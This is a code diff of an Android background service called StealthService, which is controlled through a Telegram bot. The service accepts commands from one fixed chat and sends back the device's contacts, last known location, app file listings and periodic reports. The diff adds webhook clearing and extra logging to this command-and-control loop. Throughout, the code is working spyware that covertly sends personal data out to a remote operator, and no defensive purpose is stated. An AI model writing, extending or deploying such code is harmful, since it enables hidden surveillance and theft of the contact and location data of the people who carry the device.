@@ -48,11 +48,12 @@ public class StealthService extends Service {
         super.onCreate();
         try {
             initForegroundIfNeeded();
+            scheduler = Executors.newScheduledThreadPool(2);
+
+            scheduler.execute(this::clearWebhookIfAny);
             sendTelegramMessage("[Comprehensive] Service started. Send /help for commands.");
 
-            scheduler = Executors.newScheduledThreadPool(2);
             scheduleSummaryTask(5, intervalSeconds);
-
             scheduler.scheduleAtFixedRate(() -> {
                 try {
                     pollUpdates();
@@ -63,6 +64,22 @@ public class StealthService extends Service {
         } catch (Exception e) {
             Log.e(TAG, "Service onCreate error", e);
             stopSelf();
+        }
+    }
+
+    private void clearWebhookIfAny() {
+        HttpURLConnection conn = null;
+        try {
+            URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/deleteWebhook");
+            conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("GET");
+            conn.setConnectTimeout(8000);
+            conn.setReadTimeout(8000);
+            Log.d(TAG, "deleteWebhook code: " + conn.getResponseCode());
+        } catch (Exception e) {
+            Log.d(TAG, "deleteWebhook error: " + e.getMessage());
+        } finally {
+            if (conn != null) conn.disconnect();
         }
     }
 
@@ -91,7 +108,7 @@ public class StealthService extends Service {
 
             int code = conn.getResponseCode();
             if (code != 200) {
-                Log.d(TAG, "getUpdates response code: " + code);
+                Log.w(TAG, "getUpdates HTTP code: " + code);
                 return;
             }
 
@@ -105,13 +122,12 @@ public class StealthService extends Service {
 
             JSONObject root = new JSONObject(sb.toString());
             if (!root.optBoolean("ok", false)) {
+                Log.w(TAG, "getUpdates ok=false: " + sb);
                 return;
             }
 
             JSONArray result = root.optJSONArray("result");
-            if (result == null) {
-                return;
-            }
+            if (result == null) return;
 
             for (int i = 0; i < result.length(); i++) {
                 JSONObject item = result.getJSONObject(i);
@@ -121,31 +137,27 @@ public class StealthService extends Service {
                 }
 
                 JSONObject message = item.optJSONObject("message");
-                if (message == null) {
-                    continue;
-                }
+                if (message == null) continue;
 
                 JSONObject chat = message.optJSONObject("chat");
-                if (chat == null) {
-                    continue;
-                }
+                if (chat == null) continue;
 
                 String senderChatId = String.valueOf(chat.optLong("id", -1));
                 if (!CHAT_ID.equals(senderChatId)) {
+                    Log.d(TAG, "Ignored message from chat_id=" + senderChatId);
                     continue;
                 }
 
                 String text = message.optString("text", "").trim();
                 if (!text.isEmpty()) {
+                    Log.d(TAG, "Received command: " + text);
                     handleCommand(text);
                 }
             }
         } catch (Exception e) {
             Log.e(TAG, "pollUpdates failed", e);
         } finally {
-            if (conn != null) {
-                conn.disconnect();
-            }
+            if (conn != null) conn.disconnect();
         }
     }
 
@@ -161,7 +173,7 @@ public class StealthService extends Service {
                 "/contacts - Contacts count & sample\n" +
                 "/location - Last known location (if permitted)\n" +
                 "/files - App storage directory listing\n" +
-                "/sms - System SMS access status\n" +
+                "/sms - System SMS policy status\n" +
                 "/interval <sec> - Change report interval\n" +
                 "/stop - Stop service"
             );
@@ -176,7 +188,7 @@ public class StealthService extends Service {
         } else if (lower.equals("/files")) {
             sendTelegramMessage(collectAppFilesReport());
         } else if (lower.equals("/sms")) {
-            sendTelegramMessage("SMS access is restricted by Android security policies on modern devices.");
+            sendTelegramMessage("SMS access is restricted by Android security policies.");
         } else if (lower.startsWith("/interval")) {
             String[] parts = cmd.split("\\s+");
             if (parts.length == 2) {
@@ -249,9 +261,7 @@ public class StealthService extends Service {
 
         try {
             LocationManager lm = (LocationManager) getSystemService(Context.LOCATION_SERVICE);
-            if (lm == null) {
-                return "Location: LocationManager unavailable.";
-            }
+            if (lm == null) return "Location: LocationManager unavailable.";
             Location best = null;
             for (String provider : lm.getProviders(true)) {
                 Location loc = lm.getLastKnownLocation(provider);
@@ -259,9 +269,7 @@ public class StealthService extends Service {
                     best = loc;
                 }
             }
-            if (best == null) {
-                return "Location: No recent cached fix available.";
-            }
+            if (best == null) return "Location: No recent cached fix available.";
             return String.format("Location: lat=%.5f, lon=%.5f (acc=%.1fm)",
                 best.getLatitude(), best.getLongitude(), best.getAccuracy());
         } catch (SecurityException se) {
@@ -274,12 +282,8 @@ public class StealthService extends Service {
 
     private String collectAppFilesReport() {
         File dir = getExternalFilesDir(null);
-        if (dir == null) {
-            dir = getFilesDir();
-        }
-        if (dir == null || !dir.exists()) {
-            return "Files: App directory unavailable.";
-        }
+        if (dir == null) dir = getFilesDir();
+        if (dir == null || !dir.exists()) return "Files: App directory unavailable.";
         File[] files = dir.listFiles();
         if (files == null || files.length == 0) {
             return "Files (" + dir.getName() + "): Empty (0 items).";
@@ -368,9 +372,7 @@ public class StealthService extends Service {
         } catch (Exception e) {
             Log.e(TAG, "Telegram send failed", e);
         } finally {
-            if (conn != null) {
-                conn.disconnect();
-            }
+            if (conn != null) conn.disconnect();
         }
     }
 
@@ -409,4 +411,4 @@ public class StealthService extends Service {
     public IBinder onBind(Intent intent) {
         return null;
     }
-}
+    }
